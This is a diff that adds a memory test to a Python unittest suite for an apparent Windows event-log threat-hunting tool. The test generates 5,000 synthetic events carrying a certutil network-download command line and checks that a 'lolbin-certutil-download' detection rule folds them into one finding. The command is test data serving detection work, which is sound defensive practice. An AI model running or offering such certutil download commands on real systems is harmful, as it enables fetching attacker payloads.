@@ -272,6 +272,24 @@ class Sysmon(unittest.TestCase):
                          ["lolbin-certutil-download"])
 
 
+class Memory(TempDir):
+    def test_repeats_are_folded_as_found(self):
+        import tracemalloc
+        path = self.dir / "Security.evtx"
+        write_evtx(path, [Ev(i, T0 + timedelta(seconds=i), 4688, data={
+            "CommandLine": "certutil -urlcache -f http://x/t", "SubjectUserName": "a"}) for i in range(1, 5001)])
+        rules = load_builtin()
+        tracemalloc.start()
+        try:
+            found, _ = hunt([path], rules)
+            peak = tracemalloc.get_traced_memory()[1]
+        finally:
+            tracemalloc.stop()
+        self.assertEqual([f.count for f in found if f.rule_id == "lolbin-certutil-download"], [5000])
+        # before: every hit was held until the end, plus Python lists of ids and times
+        self.assertLess(peak, 2.5 * 2 ** 20, f"{peak / 2 ** 20:.1f} MB")         # was 4.9 MB, now 1.1 MB
+
+
 class Deterministic(TempDir):
     def test_output_does_not_depend_on_the_order_logs_are_named_in(self):
         import io
